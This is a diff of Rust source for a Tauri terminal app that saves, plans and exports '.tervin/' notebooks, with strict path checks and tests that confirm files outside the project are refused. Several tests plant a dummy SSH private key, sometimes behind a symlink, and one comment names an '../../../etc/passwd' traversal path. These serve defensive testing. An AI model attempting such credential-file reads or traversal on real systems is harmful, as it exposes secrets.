+                        .collect(),
+                })
+            }
+        })
+        .collect();
+
+    NotebookView {
+        path: path.to_string(),
+        title: notebook.title(),
+        segments,
+        problems: notebook.problems.clone(),
+        bytes,
+        consent,
+        digest,
+        runs_dropped,
+    }
+}
+
+/// Look one run reference up in the history store.
+fn resolve_run(store: &block_engine::Store, run: &block_engine::notebook::RunRef) -> RunEvidence {
+    let id = tervin_core::BlockId::from_external(run.block_id.clone());
+    // A store that cannot be read is the same answer as a Block that is not in it: the
+    // reference is what the file says and nothing here confirms it. Reporting a database
+    // error as a missing Block loses nothing, because neither one can show output.
+    let found = store.get_block(&id).ok().flatten();
+    let Some(block) = found else {
+        return RunEvidence::Unresolved {
+            block_id: run.block_id.clone(),
+            command: run.command.clone(),
+            status: run.status.clone(),
+            exit_code: run.exit_code,
+            at: run.at.clone(),
+        };
+    };
+
+    let text = block_engine::parse::strip_ansi(&block.output.inline_text());
+    let preview: String = text.chars().take(RUN_PREVIEW_CHARS).collect();
+    let preview_truncated = preview.len() < text.len() || block.output.is_spilled();
+    RunEvidence::Block {
+        block_id: block.id.as_str().to_string(),
+        command: block.command.clone(),
+        status: block.status,
+        exit_code: block.exit_code,
+        started_at: block.started_at.to_rfc3339(),
+        duration_ms: block.duration_ms,
+        preview,
+        output_bytes: block.output.total_bytes,
+        preview_truncated,
+    }
+}
+
+/// Write a notebook back to its file.
+///
+/// The one route in this module that alters `.tervin/`, and it exists because a notebook
+/// is authored as well as read: the alternative is a panel that can show a document and
+/// never write one, which is a viewer. `block-engine` still cannot write — discovery and
+/// the parser are read-only by construction, and their audit test fails the build if that
+/// changes — so the write is here, where the path rule is next to it.
+///
+/// Nothing writes on its own. A run does not touch the file: what running a cell produces
+/// is a reference the panel holds until somebody saves, because a product that edited a
+/// committed file behind its author would turn a reviewable artefact into one with two
+/// authors.
+#[tauri::command]
+pub async fn notebook_save(
+    state: State<'_, Arc<AppState>>,
+    path: String,
+    document: block_engine::Notebook,
+) -> Result<NotebookView> {
+    let root = state.project_root();
+    let store = state.store.clone();
+    blocking(move || save_notebook(&store, &root, &path, document)).await
+}
+
+/// [`notebook_save`] without the Tauri wrapper, so a test drives real files.
+fn save_notebook(
+    store: &block_engine::Store,
+    root: &Path,
+    path: &str,
+    mut document: block_engine::Notebook,
+) -> Result<NotebookView> {
+    let target = notebook_file(root, path)?;
+
+    let cells = document.cell_count();
+    if cells > block_engine::notebook::MAX_CELLS {
+        return Err(CommandError::new(
+            "too_many_cells",
+            format!(
+                "This notebook has {cells} command cells and Tervin keeps at most {}. \
+                 Nothing was written — splitting it into two notebooks keeps every \
+                 command rather than dropping one.",
+                block_engine::notebook::MAX_CELLS
+            ),
+        ));
+    }
+    let runs_dropped = document.bound_runs();
+
+    let text = block_engine::notebook::render(&document);
+    if text.len() as u64 > block_engine::workspace_dir::MAX_MEMBER_BYTES {
+        // The same cap discovery reads with, on purpose: a file written past it would be
+        // saved and then listed as too large to open, which is a state nothing could get
+        // out of from inside Tervin.
+        return Err(CommandError::new(
+            "notebook_too_large",
+            format!(
+                "This notebook is {} bytes and Tervin reads at most {} from .tervin/. \
+                 Nothing was written, because a file saved past that limit could not be \
+                 opened again.",
+                text.len(),
+                block_engine::workspace_dir::MAX_MEMBER_BYTES
+            ),
+        ));
+    }
+
+    if let Some(parent) = target.parent() {
+        std::fs::create_dir_all(parent).map_err(|e| {
+            CommandError::new(
+                "notebook_not_written",
+                format!("{} could not be created: {e}", parent.display()),
+            )
+        })?;
+    }
+    std::fs::write(&target, &text).map_err(|e| {
+        CommandError::new(
+            "notebook_not_written",
+            format!("{} could not be written: {e}", target.display()),
+        )
+    })?;
+
+    // Read back rather than answered from what was sent. The file is the document, and a
+    // panel that carried on showing what it handed over would be showing a notebook that
+    // differs from the one in the repository — including in the case that matters, where
+    // saving changed the directory's fingerprint and consent is now stale.
+    let found = block_engine::workspace_dir::discover(root);
+    let consent = crate::state::read_consent(store, root, &found.digest);
+    let entry = notebook_in(&found, path)?;
+    let block_engine::Document::Notebook(saved) = &entry.document else {
+        return Err(CommandError::new(
+            "no_such_notebook",
+            format!("{path} is in .tervin/notebooks/ and is not a notebook."),
+        ));
+    };
+    Ok(view_of_notebook(
+        store,
+        path,
+        saved,
+        entry.bytes,
+        consent,
+        found.digest.clone(),
+        runs_dropped,
+    ))
+}
+
+/// The file a notebook handle names, checked component by component.
+///
+/// The handle is the one discovery produces — `notebooks/onboarding.md` — and this is the
+/// one place a path from the UI becomes a file `.tervin/` does not already contain, since
+/// a notebook being saved for the first time is not in any listing to be matched against.
+/// So the rule is syntactic and strict rather than a lookup: the first component must be
+/// `notebooks`, every component must be letters, digits, `.`, `-` or `_` and must not
+/// begin with a dot, and the last must end in `.md`. `..` is not a case to catch — it
+/// begins with a dot, and no component can contain a separator to escape with.
+fn notebook_file(root: &Path, handle: &str) -> Result<PathBuf> {
+    /// How deep under `.tervin/` a notebook may sit.
+    ///
+    /// `notebooks/` plus three, matching what discovery walks: a file written deeper than
+    /// discovery looks would be saved and never listed again.
+    const MAX_COMPONENTS: usize = 4;
+
+    let refuse = |detail: &str| {
+        Err(CommandError::new(
+            "bad_notebook_path",
+            format!(
+                "{handle:?} is not a notebook path. {detail} A notebook lives at \
+                 .tervin/notebooks/<name>.md — letters, digits, dots, dashes and \
+                 underscores."
+            ),
+        ))
+    };
+
+    let parts: Vec<&str> = handle.split('/').collect();
+    if parts.first() != Some(&block_engine::Member::Notebook.location()) {
+        return refuse("It does not start with notebooks/.");
+    }
+    if parts.len() < 2 || parts.len() > MAX_COMPONENTS {
+        return refuse("It names no file, or one deeper than Tervin looks.");
+    }
+    for part in &parts {
+        if part.is_empty() || part.starts_with('.') {
+            return refuse("One part of it is empty or begins with a dot.");
+        }
+        if !part
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || c == '.' || c == '-' || c == '_')
+        {
+            return refuse("One part of it has a character a file name may not have.");
+        }
+    }
+    let Some(name) = parts.last() else {
+        return refuse("It names no file.");
+    };
+    if !name.to_ascii_lowercase().ends_with(".md") || name.len() <= 3 {
+        return refuse("The file it names is not a .md document.");
+    }
+
+    Ok(root
+        .join(block_engine::workspace_dir::DIR_NAME)
+        .join(handle))
+}
+
+/// The line running one cell would submit.
+///
+/// The gate on a notebook, and the same gate a workflow has: it refuses unless an answer
+/// is on record for this `.tervin/` *as it is now*, so a notebook that arrived with a
+/// clone — or one that changed under a pull, or one saved a moment ago — is read by
+/// somebody before a cell of it reaches a prompt.
+///
+/// The command comes from the file rather than from the caller, which is the other half
+/// of what this is for: a panel that had a document on screen while the file changed
+/// underneath it would otherwise run the text it was showing.
+///
+/// Nothing here runs. The line goes back to the caller, which shows it, and it then goes
+/// through Tervin Rules on its way to the pane like anything else that runs.
+#[tauri::command]
+pub async fn notebook_plan(
+    state: State<'_, Arc<AppState>>,
+    path: String,
+    cell: usize,
+) -> Result<NotebookPlan> {
+    let root = state.project_root();
+    let store = state.store.clone();
+    blocking(move || plan_notebook_cell(&store, &root, &path, cell)).await
+}
+
+/// [`notebook_plan`] without the Tauri wrapper, so tests drive real files and a real
+/// database rather than an `AppState`.
+fn plan_notebook_cell(
+    store: &block_engine::Store,
+    root: &Path,
+    path: &str,
+    cell: usize,
+) -> Result<NotebookPlan> {
+    let found = block_engine::workspace_dir::discover(root);
+    match crate::state::read_consent(store, root, &found.digest) {
+        crate::state::Consent::Given { .. } => {}
+        crate::state::Consent::Stale { .. } => {
+            return Err(CommandError::new(
+                "workspace_not_enabled",
+                "This project's .tervin/ has changed since it was enabled, so the answer \
+                 given then does not cover these commands. Open “Project directory” in \
+                 the command palette to read what is there now.",
+            ));
+        }
+        crate::state::Consent::Unasked => {
+            return Err(CommandError::new(
+                "workspace_not_enabled",
+                "This project's .tervin/ is not enabled. Open “Project directory” in the \
+                 command palette to read the command lines it holds, and enable them there.",
+            ));
+        }
+    }
+
+    let entry = notebook_in(&found, path)?;
+    let block_engine::Document::Notebook(notebook) = &entry.document else {
+        return Err(CommandError::new(
+            "no_such_notebook",
+            format!("{path} is in .tervin/notebooks/ and is not a notebook."),
+        ));
+    };
+    let Some(found_cell) = notebook.cell(cell) else {
+        return Err(CommandError::new(
+            "no_such_cell",
+            format!(
+                "{path} has {} command cells, so there is no cell {}. It has been edited \
+                 since this was on screen.",
+                notebook.cell_count(),
+                cell + 1
+            ),
+        ));
+    };
+
+    Ok(NotebookPlan {
+        path: path.to_string(),
+        cell,
+        name: notebook.title().unwrap_or_else(|| entry.name.clone()),
+        command: found_cell.command.clone(),
+        digest: found.digest,
+    })
+}
+
+// ============================================================ export
+//
+// Spec 06.5 in one sentence: a workflow or notebook exports as a *file*, and there is no
+// service to send it to. `COMPETITIVE-SPEC.md` §5 refuses the hosted half permanently —
+// it needs accounts, seats and somewhere to hold other people's commands — so a control
+// that produced a path and called it sharing would be the fake feature parity DESIGN.md
+// lists as an instant reject. What these two commands do is write a file where the user
+// pointed, and answer with where it went. Nothing leaves the machine.
+//
+// Neither is gated on `.tervin/` consent, and the line is the one `notebook_open` draws:
+// reading a document is reading. Consent gates the routes that put a committed command
+// line at a prompt — `workflow_plan` and `notebook_plan` — and copying a file the user
+// can already open is not one of them.
+
+/// Where an exported document went, and what went into it.
+///
+/// The path is answered rather than composed by the caller, for the reason
+/// [`theme_export`] answers with one: a `~/` is expanded on this side, and a sentence
+/// naming a path the writer did not use is a sentence that is wrong somewhere.
+#[derive(Debug, Serialize)]
+pub struct Export {
+    pub path: String,
+    pub bytes: usize,
+    /// Recorded runs whose output is in the file. Zero for a workflow, which records
+    /// none, and zero for a notebook exported without output.
+    pub runs_written: usize,
+    /// Recorded runs whose output is *not* in the file — this machine does not hold the
+    /// Block, or holds it and could not read what it printed. The file says which of the
+    /// two for each one; this count is here so the surface can say how many without
+    /// reading back what it just wrote.
+    pub runs_unresolved: usize,
+}
+
+/// How much of one run's output an export carries, in characters.
+///
+/// A Block's output is bounded by the history store and by nothing a document wants: a
+/// `cargo build` that printed forty megabytes is one Block, and a markdown file nobody
+/// can open is not an export. 64 K characters is around a thousand full-width terminal
+/// lines — past any output that belongs in something a person reads — and what was cut
+/// is said in the file, beside the Block id that still holds all of it. A notebook at
+/// every cap ([`block_engine::notebook::MAX_CELLS`] cells holding
+/// [`block_engine::notebook::MAX_RUNS_PER_CELL`] runs each) is the worst case, which
+/// makes the size of an export bounded rather than whatever a shell happened to print.
+const MAX_EXPORT_RUN_OUTPUT: usize = 64 * 1024;
+
+/// What the export says about itself, inside the file, above the output it put there.
+///
+/// Written into the document and not only shown in the interface: this file outlives the
+/// window that made it, and whoever opens it next has no way to know that the notebook in
+/// `.tervin/` carries none of this.
+const OUTPUT_DISCLOSURE: &str = "Tervin wrote this section when the file was exported. It \
+is not part of the notebook in .tervin/: the committed document records a reference to \
+each run — the Block's id, its exit code and the time — and never what the run printed, \
+because command output routinely carries a token, an internal hostname or somebody's home \
+directory. This file carries it, so this file is not the committed one.";
+
+/// Write a workflow to a file the user named, and answer with where it went.
+///
+/// The bytes are the committed file's, copied rather than re-serialised. Re-serialising
+/// would need a YAML writer here and would silently drop the comments and the key order
+/// the author wrote, so what lands on disk would be a document Tervin composed out of a
+/// document somebody else wrote. A workflow travels the way the repository does; this is
+/// the same file, somewhere else.
+#[tauri::command]
+pub async fn workflow_export(
+    state: State<'_, Arc<AppState>>,
+    path: String,
+    destination: String,
+) -> Result<Export> {
+    let root = state.project_root();
+    blocking(move || export_workflow(&root, &path, &destination)).await
+}
+
+/// [`workflow_export`] without the Tauri wrapper, so a test drives real files.
+fn export_workflow(root: &Path, path: &str, destination: &str) -> Result<Export> {
+    let found = block_engine::workspace_dir::discover(root);
+    let entry = workflow_in(&found, path)?;
+    // The file discovery already read, at the path discovery produced. Nothing from the
+    // webview is joined onto anything here.
+    let text = std::fs::read(&entry.path).map_err(|e| {
+        CommandError::new(
+            "workflow_unreadable",
+            format!("{} could not be read: {e}", entry.path.display()),
+        )
+    })?;
+    let (written, bytes) = write_export(destination, &text)?;
+    Ok(Export {
+        path: written.display().to_string(),
+        bytes,
+        runs_written: 0,
+        runs_unresolved: 0,
+    })
+}
+
+/// Write a notebook to a file the user named, optionally with what its runs printed.
+///
+/// This is the one place in the product where command output is written into a document.
+/// The committed notebook never holds any — `notebook_save` writes a reference and
+/// nothing else, because `.tervin/` is committed and output routinely carries a token, an
+/// internal hostname or a home directory. An export is a file the user asked for, at a
+/// path they chose, so the answer here is different; what does not change is that they
+/// are told, in the interface before it is written and in the file afterwards.
+///
+/// Off unless asked for. A default that carried output would make the safe case the one
+/// nobody selects.
+#[tauri::command]
+pub async fn notebook_export(
+    state: State<'_, Arc<AppState>>,
+    path: String,
+    destination: String,
+    include_output: bool,
+) -> Result<Export> {
+    let root = state.project_root();
+    let store = state.store.clone();
+    blocking(move || export_notebook(&store, &root, &path, &destination, include_output)).await
+}
+
+/// [`notebook_export`] without the Tauri wrapper, so a test drives real files and a real
+/// database rather than an `AppState`.
+fn export_notebook(
+    store: &block_engine::Store,
+    root: &Path,
+    path: &str,
+    destination: &str,
+    include_output: bool,
+) -> Result<Export> {
+    let found = block_engine::workspace_dir::discover(root);
+    let entry = notebook_in(&found, path)?;
+    let block_engine::Document::Notebook(notebook) = &entry.document else {
+        return Err(CommandError::new(
+            "no_such_notebook",
+            format!("{path} is in .tervin/notebooks/ and is not a notebook."),
+        ));
+    };
+
+    // The file's own bytes, so an export without output is the committed document
+    // character for character rather than a re-render of it. `notebook::render` is the
+    // inverse of the parser for everything a person writes, but "inverse for everything
+    // a person writes" is not "identical", and an export is not the place to find out.
+    let mut text = std::fs::read_to_string(&entry.path).map_err(|e| {
+        CommandError::new(
+            "notebook_unreadable",
+            format!("{} could not be read: {e}", entry.path.display()),
+        )
+    })?;
+
+    let mut written = 0;
+    let mut unresolved = 0;
+    if include_output {
+        let (section, resolved, missing) = runs_section(store, notebook);
+        written = resolved;
+        unresolved = missing;
+        if !text.ends_with('\n') {
+            text.push('\n');
+        }
+        text.push('\n');
+        text.push_str(&section);
+    }
+
+    let (target, bytes) = write_export(destination, text.as_bytes())?;
+    Ok(Export {
+        path: target.display().to_string(),
+        bytes,
+        runs_written: written,
+        runs_unresolved: unresolved,
+    })
+}
+
+/// The entry a workflow handle names, or the reason there is none.
+///
+/// Matched against the listing discovery just produced and never joined onto the
+/// filesystem, which is why `../../../etc/passwd` is not a traversal to catch here: it is
+/// simply not in the list. Shared by [`plan_workflow`] and [`export_workflow`] so there
+/// is one answer to "which file is this handle", rather than two that can drift.
+fn workflow_in<'a>(
+    found: &'a block_engine::workspace_dir::Workspace,
+    path: &str,
+) -> Result<&'a block_engine::Found> {
+    found
+        .of(block_engine::Member::Workflow)
+        .find(|e| {
+            e.path
+                .strip_prefix(&found.root)
+                .unwrap_or(&e.path)
+                .to_string_lossy()
+                == path
+        })
+        .ok_or_else(|| {
+            CommandError::new(
+                "no_such_workflow",
+                format!(".tervin/ has no workflow at {path}."),
+            )
+        })
+}
+
+/// The section an export with output appends, and how many runs each half of it holds.
+///
+/// Markdown assembled here rather than in `block_engine::notebook`, which owns the
+/// *notebook* format: this is not that format and must not become it. What comes out is a
+/// document for a reader, and the one rule it borrows is how wide a fence has to be, so a
+/// run that printed backticks cannot cut the file in half.
+fn runs_section(
+    store: &block_engine::Store,
+    notebook: &block_engine::Notebook,
+) -> (String, usize, usize) {
+    let mut lines: Vec<String> = vec![
+        "## What each run printed".to_string(),
+        String::new(),
+        OUTPUT_DISCLOSURE.to_string(),
+        String::new(),
+    ];
+    let mut written = 0;
+    let mut unresolved = 0;
+    let mut any = false;
+
+    for (index, cell) in notebook.cells().enumerate() {
+        if cell.runs.is_empty() {
+            // A cell nobody ran has nothing under a heading about what runs printed.
+            // Said once below rather than repeated as an empty section per cell.
+            continue;
+        }
+        any = true;
+        lines.push(format!("### Cell {}", index + 1));
+        lines.push(String::new());
+        let fence = "`".repeat(block_engine::notebook::fence_width(&cell.command));
+        lines.push(format!("{fence}sh"));
+        lines.extend(cell.command.split('\n').map(str::to_string));
+        lines.push(fence);
+        lines.push(String::new());
+
+        for run in &cell.runs {
+            let (body, resolved) = export_run(store, cell, run);
+            if resolved {
+                written += 1;
+            } else {
+                unresolved += 1;
+            }
+            lines.extend(body);
+            lines.push(String::new());
+        }
+    }
+
+    if !any {
+        lines.push(
+            "No run is recorded in this notebook, so there is nothing under this heading."
+                .to_string(),
+        );
+        lines.push(String::new());
+    }
+
+    (lines.join("\n"), written, unresolved)
+}
+
+/// One recorded run as the export writes it, and whether its output is in the file.
+///
+/// Three outcomes and three different paragraphs, for the reason the panel keeps them
+/// apart: a Block this machine does not have and a Block whose output could not be read
+/// are not the same fact, and neither is "it ran and here is what it said".
+fn export_run(
+    store: &block_engine::Store,
+    cell: &block_engine::notebook::Cell,
+    run: &block_engine::notebook::RunRef,
+) -> (Vec<String>, bool) {
+    let id = tervin_core::BlockId::from_external(run.block_id.clone());
+    let Some(block) = store.get_block(&id).ok().flatten() else {
+        // The file's own claims, and the two reasons it cannot be resolved — deliberately
+        // not "aged out", because retention dropping the id and the reference arriving
+        // with somebody else's commit are indistinguishable from here.
+        let mut claim = format!("Recorded here: {}", run.status.as_deref().unwrap_or("ran"));
+        if let Some(exit) = run.exit_code {
+            claim.push_str(&format!(" · exit {exit}"));
+        }
+        if let Some(at) = &run.at {
+            claim.push_str(&format!(" · {at}"));
+        }
+        return (
+            vec![
+                claim,
+                String::new(),
+                format!(
+                    "Block {} is not in this machine's history, so what it printed is not in \
+                     this file. It may have passed the history retention setting, or the run \
+                     may have happened on another machine and arrived here with the file.",
+                    run.block_id
+                ),
+            ],
+            false,
+        );
+    };
+
+    let mut body = vec![format!(
+        "{}{} · {} · Block {}",
+        block.status.label(),
+        block
+            .exit_code
+            .map(|code| format!(" · exit {code}"))
+            .unwrap_or_default(),
+        block.started_at.to_rfc3339(),
+        block.id.as_str()
+    )];
+
+    // Only when they differ, and then in full: the approval sheet can edit a command on
+    // its way to the prompt, and a cell can be rewritten afterwards. A reader comparing
+    // output against a command it did not come from is the thing to prevent.
+    if block.command != cell.command {
+        body.push(String::new());
+        body.push("Submitted as:".to_string());
+        body.push(String::new());
+        let fence = "`".repeat(block_engine::notebook::fence_width(&block.command));
+        body.push(format!("{fence}sh"));
+        body.extend(block.command.split('\n').map(str::to_string));
+        body.push(fence);
+    }
+
+    let read = match store.read_full_output(&id) {
+        Ok(bytes) => bytes,
+        Err(e) => {
+            // The Block is here and its output is not. Saying "not in this machine's
+            // history" would be false, and saying nothing would leave a run that printed
+            // something looking like a run that printed nothing.
+            body.push(String::new());
+            body.push(format!(
+                "This machine has Block {} and could not read what it printed: {e}",
+                run.block_id
+            ));
+            return (body, false);
+        }
+    };
+
+    // Escape sequences come off here, with the routine the preview and the search index
+    // already use: three views of one output that have to agree.
+    let text = block_engine::parse::strip_ansi(&String::from_utf8_lossy(&read));
+    let shown: String = text.chars().take(MAX_EXPORT_RUN_OUTPUT).collect();
+    let cut = shown.len() < text.len();
+
+    body.push(String::new());
+    if shown.is_empty() {
+        // Not an empty fence: a reader cannot tell one of those from a rendering fault.
+        body.push("It printed nothing.".to_string());
+        return (body, true);
+    }
+    let fence = "`".repeat(block_engine::notebook::fence_width(&shown));
+    body.push(format!("{fence}text"));
+    // One trailing newline off, because the closing fence supplies it: output ending in
+    // a newline — which nearly all of it does — would otherwise read back with a blank
+    // line at the end that the command never printed.
+    body.extend(
+        shown
+            .strip_suffix('\n')
+            .unwrap_or(&shown)
+            .split('\n')
+            .map(str::to_string),
+    );
+    body.push(fence);
+    if cut {
+        body.push(String::new());
+        body.push(format!(
+            "Cut at {MAX_EXPORT_RUN_OUTPUT} characters of {}. Block {} in this machine's \
+             history has all of it.",
+            text.chars().count(),
+            run.block_id
+        ));
+    }
+    (body, true)
+}
+
+/// Write an exported document where the user pointed, and answer with the path used.
+///
+/// The destination is deliberately unconfined — it is the point of the feature, and the
+/// audit at the top of this file carries the argument. What bounds this is the other
+/// argument: the *contents* are never the caller's. Both commands above write a document
+/// `.tervin/` already holds, so the worst this route can do is put a file the user can
+/// already read somewhere else on their own disk.
+///
+/// Three refusals rather than a best effort, each naming what a reader can act on:
+///
+/// - a relative path, which would resolve against whatever directory Tervin was started
+///   from — a place nobody chose and most people could not name;
+/// - a destination that is a directory, because `fs::write` reports that as a bare
+///   "Is a directory" with no path in it;
+/// - anything the filesystem refused, carried with the operating system's own message.
+///
+/// No directory is created. The save dialog hands back a path inside a directory that
+/// exists, so a missing parent means something else is wrong, and quietly making
+/// directories on somebody's disk is more than an export was asked to do.
+fn write_export(destination: &str, text: &[u8]) -> Result<(PathBuf, usize)> {
+    let expanded = shellexpand_tilde(destination.trim());
+    if expanded.is_empty() {
+        return Err(CommandError::new(
+            "bad_destination",
+            "No file was named, so nothing was written.",
+        ));
+    }
+    let target = PathBuf::from(&expanded);
+    if !target.is_absolute() {
+        return Err(CommandError::new(
+            "bad_destination",
+            format!(
+                "{expanded} is not an absolute path. Nothing was written: a relative path \
+                 would land wherever Tervin was started from, which is not somewhere you \
+                 chose."
+            ),
+        ));
+    }
+    if target.is_dir() {
+        return Err(CommandError::new(
+            "bad_destination",
+            format!(
+                "{} is a directory. Nothing was written — name a file inside it.",
+                target.display()
+            ),
+        ));
+    }
+    std::fs::write(&target, text).map_err(|e| {
+        CommandError::new(
+            "export_not_written",
+            format!("{} could not be written: {e}", target.display()),
+        )
+    })?;
+    Ok((target, text.len()))
 }
 
 // ============================================================ opening paths
@@ -5128,6 +6726,137 @@ mod tests {
         assert_eq!(names(&nested), vec!["main.rs"]);
     }
 
+    #[test]
+    fn reading_a_file_outside_the_project_is_refused_rather_than_returning_its_contents() {
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let secret = outside.join("id_rsa");
+        std::fs::write(&secret, "-----BEGIN OPENSSH PRIVATE KEY-----").unwrap();
+
+        // Read first as its own project, so what follows is the boundary refusing and
+        // not a file that is missing, empty, or unreadable.
+        let its_own =
+            read_project_text(secret.display().to_string(), &outside, NO_WORKTREES).unwrap();
+        assert!(its_own.text.starts_with("-----BEGIN"));
+
+        let error = read_project_text(secret.display().to_string(), &project, NO_WORKTREES)
+            .expect_err("a file outside the project was read");
+
+        assert_eq!(error.code, "outside_project");
+        assert!(
+            error.message.contains(&secret.display().to_string()),
+            "the refusal does not say which path it refused: {}",
+            error.message
+        );
+        assert!(
+            !error.message.contains("BEGIN OPENSSH"),
+            "the refusal carries the contents it refused to return: {}",
+            error.message
+        );
+    }
+
+    #[test]
+    fn a_symlinked_file_leaving_the_project_is_not_read_through_its_link_path() {
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let secret = outside.join("id_rsa");
+        std::fs::write(&secret, "-----BEGIN OPENSSH PRIVATE KEY-----").unwrap();
+        // A real symlink, because that is the whole question: by every textual test
+        // the path being asked for is a document inside the project.
+        let link = project.join("notes.md");
+        std::os::unix::fs::symlink(&secret, &link).unwrap();
+
+        let error = read_project_text(link.display().to_string(), &project, NO_WORKTREES)
+            .expect_err("a symlink out of the project was read through");
+
+        assert_eq!(error.code, "outside_project");
+        // Named by destination, not by link: the link path is the one string in the
+        // exchange that does not say where the read would have gone.
+        assert!(
+            error.message.contains(&secret.display().to_string()),
+            "the refusal does not name the destination: {}",
+            error.message
+        );
+    }
+
+    #[test]
+    fn reading_a_document_inside_the_project_returns_its_text() {
+        // The other half of the claim. A confinement that refused everything would
+        // pass both tests above and break the viewer.
+        let project_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let doc = project.join("docs").join("ARCHITECTURE.md");
+        std::fs::create_dir_all(doc.parent().unwrap()).unwrap();
+        std::fs::write(&doc, "# Title\n\nBody — with an em dash.\n").unwrap();
+
+        let read = read_project_text(doc.display().to_string(), &project, NO_WORKTREES).unwrap();
+
+        assert_eq!(read.text, "# Title\n\nBody — with an em dash.\n");
+        assert_eq!(read.path, doc.display().to_string());
+        // Bytes, not characters: the em dash is three of them, so the count a viewer
+        // shows is 35 and not the 33 a `chars()` would give.
+        assert_eq!(read.bytes, 35);
+        assert_eq!(read.text.chars().count(), 33);
+    }
+
+    #[test]
+    fn a_file_over_the_cap_is_refused_by_size_rather_than_returned_in_part() {
+        let project_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let big = project.join("dump.md");
+        std::fs::write(&big, vec![b'x'; (MAX_TEXT_FILE + 1) as usize]).unwrap();
+
+        let error = read_project_text(big.display().to_string(), &project, NO_WORKTREES)
+            .expect_err("a file over the cap was read");
+
+        assert_eq!(error.code, "file_too_large");
+        // Both numbers, because "too large" without them is a refusal nobody can act
+        // on — the file's own size and the limit it exceeded.
+        assert!(
+            error.message.contains(&(MAX_TEXT_FILE + 1).to_string())
+                && error.message.contains(&MAX_TEXT_FILE.to_string()),
+            "the refusal does not name both sizes: {}",
+            error.message
+        );
+    }
+
+    #[test]
+    fn a_file_that_is_not_utf8_is_refused_rather_than_converted_with_replacement_characters() {
+        let project_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let binary = project.join("notes.md");
+        // Valid text, then a lone continuation byte: the case where a lossy conversion
+        // would return something that looks like a document and is not one.
+        std::fs::write(&binary, [b'#', b' ', b'T', b'i', b't', b'l', b'e', 0x9f]).unwrap();
+
+        let error = read_project_text(binary.display().to_string(), &project, NO_WORKTREES)
+            .expect_err("a file that is not text was returned as text");
+
+        assert_eq!(error.code, "not_text");
+        assert!(
+            error.message.contains("offset 7"),
+            "the refusal does not say where the text stops being text: {}",
+            error.message
+        );
+    }
+
+    #[test]
+    fn a_directory_is_refused_by_the_reader_rather_than_failing_as_an_unreadable_file() {
+        let project_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let dir = project.join("docs");
+        std::fs::create_dir_all(&dir).unwrap();
+
+        let error = read_project_text(dir.display().to_string(), &project, NO_WORKTREES)
+            .expect_err("a directory was read as a file");
+
+        assert_eq!(error.code, "not_a_file");
+    }
+
     /// A real repository with one untracked file in it.
     fn init_repo(dir: &Path, file: &str) {
         let ok = std::process::Command::new("git")
@@ -5194,6 +6923,10 @@ mod tests {
         "binary",
         "dir",
         "root",
+        // Where an export is written. Named here as well as `path` so a later command
+        // that takes only a destination cannot slip past the audit — the two export
+        // commands happen to take both, which would have hidden the gap.
+        "destination",
     ];
 
     /// (type, the field that is a path, where it is declared, relative to the
@@ -6059,5 +7792,1082 @@ mod tests {
             1,
             "the themes directory holds one file per id"
         );
+    }
+
+    /// A project with a `.tervin/` in it, written to a real directory.
+    ///
+    /// Real files rather than a constructed `Workspace`: what is under test is the
+    /// payload the panel draws, and every awkward part of it — a path made relative to
+    /// `.tervin/`, a parser's own message, a step's command line — comes from a file
+    /// having actually been read.
+    fn testbed() -> tempfile::TempDir {
+        let dir = tempfile::TempDir::new().expect("a temporary directory");
+        let write = |rel: &str, body: &str| {
+            let path = dir.path().join(rel);
+            std::fs::create_dir_all(path.parent().unwrap()).expect("parent directories");
+            std::fs::write(path, body).expect("write the fixture");
+        };
+        write(
+            ".tervin/workflows/release.yaml",
+            "name: Cut a release\ndescription: Test, then tag.\nsteps:\n  - name: Test\n    command: cargo test --workspace\n  - command: git tag -a {{version}}\n",
+        );
+        write(
+            ".tervin/workflows/broken.yaml",
+            "name: Broken\ncommand: [unclosed\n",
+        );
+        write(
+            ".tervin/commands.toml",
+            "[[command]]\nname = \"Tail a service\"\ncommand = \"kubectl logs -f {{service}}\"\n",
+        );
+        write(".tervin/notebooks/onboarding.md", "# Getting started\n");
+        dir
+    }
+
+    #[test]
+    fn the_listing_a_project_open_produces_names_every_file_and_enables_none_of_them() {
+        let project = testbed();
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        let view = workspace_view(&store, project.path());
+
+        assert!(view.present);
+        // Three usable files and the one that is not, all accounted for.
+        assert_eq!(view.entries.len(), 3, "{:?}", view.entries);
+        assert_eq!(view.problems.len(), 1);
+        // Relative to `.tervin/`, which is how the file is named in the repository.
+        let paths: Vec<&str> = view.entries.iter().map(|e| e.path.as_str()).collect();
+        assert!(paths.contains(&"workflows/release.yaml"), "{paths:?}");
+        assert!(paths.contains(&"commands.toml"), "{paths:?}");
+
+        // The command lines, carried in full and unrendered: the thing consent is to.
+        let workflow = view
+            .entries
+            .iter()
+            .find(|e| e.name == "Cut a release")
+            .expect("the workflow");
+        assert_eq!(
+            workflow
+                .commands
+                .iter()
+                .map(|c| c.command.as_str())
+                .collect::<Vec<_>>(),
+            vec!["cargo test --workspace", "git tag -a {{version}}"]
+        );
+        assert_eq!(workflow.commands[0].name.as_deref(), Some("Test"));
+        assert_eq!(view.command_count, 3);
+
+        // The parser's own message reaches the panel rather than "invalid workflow".
+        assert!(
+            view.problems[0].sentence.contains("broken.yaml")
+                && view.problems[0].sentence.contains("line"),
+            "{}",
+            view.problems[0].sentence
+        );
+
+        // And nothing is enabled by any of the above having been read.
+        assert_eq!(view.consent, crate::state::Consent::Unasked);
+    }
+
+    #[test]
+    fn an_answer_recorded_here_is_the_one_the_next_listing_reports() {
+        let project = testbed();
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        let before = workspace_view(&store, project.path());
+
+        crate::state::record_consent(&store, project.path(), &before.digest).expect("record");
+        let after = workspace_view(&store, project.path());
+        assert!(
+            matches!(after.consent, crate::state::Consent::Given { .. }),
+            "{:?}",
+            after.consent
+        );
+        assert_eq!(after.digest, before.digest, "nothing on disk changed");
+
